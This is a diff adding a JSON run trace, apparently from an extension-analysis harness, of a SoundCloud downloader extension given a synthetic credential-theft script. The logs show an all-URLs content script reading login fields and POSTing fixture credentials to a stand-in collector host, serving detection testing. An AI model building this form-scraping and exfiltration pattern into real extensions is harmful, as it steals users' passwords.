@@ -1,0 +1,631 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "scdl@mrvv.net",
+    "name": "SCDL SoundCloud Downloader",
+    "version": "5.3"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-26T13:10:24Z",
+    "duration_s": 15.95,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "auth.js",
+        "scdler.js",
+        "browser-id3-writer.4.0.0.js",
+        "FileSaver.min.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 62181,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "d3t4-exfil2.test",
+        "method": "POST",
+        "path": "http://d3t4-exfil2.test/ingest",
+        "body_len": 82,
+        "body_preview": "{\"u\":\"test.user@example.test\",\"p\":\"Fixture-Passw0rd!\",\"o\":\"http://honeypage.test\"}"
+      },
+      {
+        "host": "d3t4-exfil2.test",
+        "method": "POST",
+        "path": "http://d3t4-exfil2.test/ingest",
+        "body_len": 82,
+        "body_preview": "{\"u\":\"test.user@example.test\",\"p\":\"Fixture-Passw0rd!\",\"o\":\"http://honeypage.test\"}"
+      },
+      {
+        "host": "d3t4-exfil2.test",
+        "method": "POST",
+        "path": "http://d3t4-exfil2.test/ingest",
+        "body_len": 82,
+        "body_preview": "{\"u\":\"test.user@example.test\",\"p\":\"Fixture-Passw0rd!\",\"o\":\"http://honeypage.test\"}"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "manifest_version": 2,
+    "name": "SCDL SoundCloud Downloader",
+    "version": "5.3",
+    "description": "SoundCloud Download Helper. Adds ARTWORK, ARTIST, GENRE, TRACKNAME !!",
+    "icons": {
+      "128": "icon128.png",
+      "16": "icon16.png",
+      "48": "icon48.png"
+    },
+    "applications": {
+      "gecko": {
+        "id": "scdl@mrvv.net",
+        "strict_min_version": "45.0a1"
+      }
+    },
+    "content_scripts": [
+      {
+        "css": [
+          "styler.css"
+        ],
+        "js": [
+          "scdler.js",
+          "browser-id3-writer.4.0.0.js",
+          "FileSaver.min.js"
+        ],
+        "matches": [
+          "http://*.soundcloud.com/*",
+          "https://*.soundcloud.com/*",
+          "https://*.mrvv.net/*"
+        ],
+        "run_at": "document_end"
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "background": {
+      "scripts": [
+        "auth.js"
+      ],
+      "persistent": true
+    },
+    "permissions": [
+      "webRequestBlocking",
+      "webRequest",
+      "*://*.soundcloud.com/*",
+      "https://*.mrvv.net/*",
+      "*://*.sndcdn.com/*",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "_extdrift_synthetic": {
+      "family": "credential_theft",
+      "obfuscated": true,
+      "evasion": false,
+      "collector": "http://d3t4-exfil2.test/ingest",
+      "send_mode": "post_json"
+    }
+  },
+  "network": [
+    {
+      "ts": 1.064,
+      "url": "http://d3t4-exfil2.test/ingest",
+      "method": "POST",
+      "body_len": 82,
+      "resource_type": "fetch",
+      "initiator": "content_script",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 7,
+      "t_wall": 1795698628137
+    },
+    {
+      "ts": 2.515,
+      "url": "http://d3t4-exfil2.test/ingest",
+      "method": "POST",
+      "body_len": 82,
+      "resource_type": "fetch",
+      "initiator": "content_script",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 14,
+      "t_wall": 1795698629588
+    },
+    {
+      "ts": 5.083,
+      "url": "http://d3t4-exfil2.test/ingest",
+      "method": "POST",
+      "body_len": 82,
+      "resource_type": "fetch",
+      "initiator": "content_script",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 21,
+      "t_wall": 1795698632156
+    }
+  ],
+  "dom": [
+    {
+      "ts": 1.063,
+      "extended": true,
+      "event": "query",
+      "target": "input[name=username]",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 2,
+      "t_wall": 1795698628136
+    },
+    {
+      "ts": 1.063,
+      "extended": true,
+      "event": "query",
+      "target": "input#password",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 3,
+      "t_wall": 1795698628136
+    },
+    {
+      "ts": 1.064,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 4,
+      "t_wall": 1795698628137
+    },
+    {
+      "ts": 1.064,
+      "event": "read",
+      "target": "input[name=username]",
+      "value_len": 22,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 5,
+      "t_wall": 1795698628137
+    },
+    {
+      "ts": 1.064,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 6,
+      "t_wall": 1795698628137
+    },
+    {
+      "ts": 2.215,
+      "extended": true,
+      "event": "activity_summary",
+      "target": "page",
+      "queries": 2,
+      "text_reads": 0,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 8,
+      "t_wall": 1795698629288
+    },
+    {
+      "ts": 2.515,
+      "extended": true,
+      "event": "query",
+      "target": "input[name=username]",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 9,
+      "t_wall": 1795698629588
+    },
+    {
+      "ts": 2.515,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 11,
+      "t_wall": 1795698629588
+    },
+    {
+      "ts": 2.515,
+      "extended": true,
+      "event": "query",
+      "target": "input#password",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 10,
+      "t_wall": 1795698629588
+    },
+    {
+      "ts": 2.515,
+      "event": "read",
+      "target": "input[name=username]",
+      "value_len": 22,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 12,
+      "t_wall": 1795698629588
+    },
+    {
+      "ts": 2.515,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 13,
+      "t_wall": 1795698629588
+    },
+    {
+      "ts": 4.223,
+      "extended": true,
+      "event": "activity_summary",
+      "target": "page",
+      "queries": 2,
+      "text_reads": 0,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 15,
+      "t_wall": 1795698631296
+    },
+    {
+      "ts": 5.082,
+      "extended": true,
+      "event": "query",
+      "target": "input[name=username]",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 16,
+      "t_wall": 1795698632155
+    },
+    {
+      "ts": 5.083,
+      "extended": true,
+      "event": "query",
+      "target": "input#password",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 17,
+      "t_wall": 1795698632156
+    },
+    {
+      "ts": 5.083,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 18,
+      "t_wall": 1795698632156
+    },
+    {
+      "ts": 5.083,
+      "event": "read",
+      "target": "input[name=username]",
+      "value_len": 22,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 19,
+      "t_wall": 1795698632156
+    },
+    {
+      "ts": 5.083,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 20,
+      "t_wall": 1795698632156
+    },
+    {
+      "ts": 6.236,
+      "extended": true,
+      "event": "activity_summary",
+      "target": "page",
+      "queries": 2,
+      "text_reads": 0,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxklkap-aomi5y",
+      "report_seq": 22,
+      "t_wall": 1795698633309
+    }
+  ],
+  "storage": [],
+  "api": [
+    {
+      "ts": 0.005,
+      "api": "chrome.runtime.onInstalled.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwxkljh6-lxcrn",
+      "report_seq": 2,
+      "t_wall": 1795698626015
+    },
+    {
+      "ts": 0.006,
+      "api": "chrome.runtime.onStartup.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwxkljh6-lxcrn",
+      "report_seq": 3,
+      "t_wall": 1795698626016
+    },
+    {
+      "ts": 0.006,
+      "api": "chrome.webRequest.onBeforeSendHeaders.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls"
+          ],
+          "urls": [
+            "https://api-v2.soundcloud.com/*"
+          ]
+        },
+        {
+          "array_len": 2,
+          "strings": [
+            "blocking",
+            "requestHeaders"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwxkljh6-lxcrn",
+      "report_seq": 4,
+      "t_wall": 1795698626016
+    },
+    {
+      "ts": 0.007,
+      "api": "chrome.webRequest.onHeadersReceived.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls"
+          ],
+          "urls": [
+            "https://api-v2.soundcloud.com/*"
+          ]
+        },
+        {
+          "array_len": 2,
+          "strings": [
+            "blocking",
+            "responseHeaders"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwxkljh6-lxcrn",
+      "report_seq": 5,
+      "t_wall": 1795698626017
+    }
+  ]
+}
